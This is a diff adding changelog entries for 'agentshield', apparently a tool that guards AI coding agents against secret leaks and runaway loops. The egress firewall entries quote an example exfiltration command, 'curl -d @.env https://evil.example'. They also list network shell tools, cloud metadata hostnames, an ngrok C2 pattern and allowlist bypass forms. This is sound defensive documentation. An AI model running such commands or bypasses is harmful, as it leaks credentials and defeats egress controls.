@@ -6,6 +6,19 @@ The format is based on [Keep a Changelog](https://keepachangelog.com/en/1.1.0/).
 
 ## [Unreleased]
 
+## [0.3.1] - 2026-12-23
+
+### Fixed
+- **Shell Command Egress & IMDS Bypass Hardening (`src/egress-filter.ts`, `src/sandbox.ts`, `#171`)**: Added shell argument tokenization and per-tool destination extraction across `curl`, `wget`, `iwr`/`irm`, `nc`/`ncat`, `socat`, `telnet`, `ssh`, and `ping` to block scheme-less metadata hostnames (`metadata.google.internal`, `instance-data`), C2 domains (`*.ngrok.io`), flag-order-agnostic domain allowlist bypasses, IPv4-mapped IPv6 forms (`[::ffff:127.0.0.1]`), quote-splitting, non-HTTP schemes, and normalized shell variants using single-pass ANSI-C decoding.
+
+## [0.3.0] - 2026-12-23
+
+### Added
+- **Hard Deny Wall (`agentshield protect`, `deny`, `allow`, `hook pre-tool`) (`src/protect.ts`, `src/cli.ts`)**: Single-command setup writing `.agentshield/deny.json`, syncing `.gitignore`/`.claudeignore`/`.cursorignore`, wiring Claude Code, Cursor, Windsurf `PreToolUse` hooks + git pre-commit gate, and exiting `2` on denied secret file/pattern reads or searches.
+- **Encrypted Local Vault & Fake-Token Proxy (`agentshield vault`, `agentshield proxy-run`) (`src/fake-token-proxy.ts`)**: Stores real API keys encrypted at rest with AES-256-GCM (`~/.agentshield/vault.enc.json`), hands AI agents `shld_proxy_<id>` placeholders, injects real secrets only over outbound HTTP/HTTPS `CONNECT` requests to per-key allowlisted domains, and scrubs echoed secrets from upstream responses.
+- **Outbound Domain Firewall (`src/egress-filter.ts`, `src/protect.ts`, `src/mcp-wrapper.ts`, `src/mcp-proxy.ts`)**: Hard-blocks Bash/MCP/WebFetch file-upload exfiltration (`curl -d @.env https://evil.example`, `wget --post-file=...`) and unapproved external domains, customizable via `allow-domain` / `deny-domain`.
+- **Loop & Spend Circuit Breaker + Blocked & Saved ROI Ledger (`agentshield stats`, `circuit-breaker`) (`src/circuit-breaker.ts`)**: Auto-kills repeated identical failing loops and session spend/call caps, persists prevented incident counts & estimated savings in `~/.agentshield/savings-stats.json`, and supports `--sync` to `https://shield.ritualdev.in`.
+
 ## [0.2.10] - 2026-12-18
 
 ### Fixed
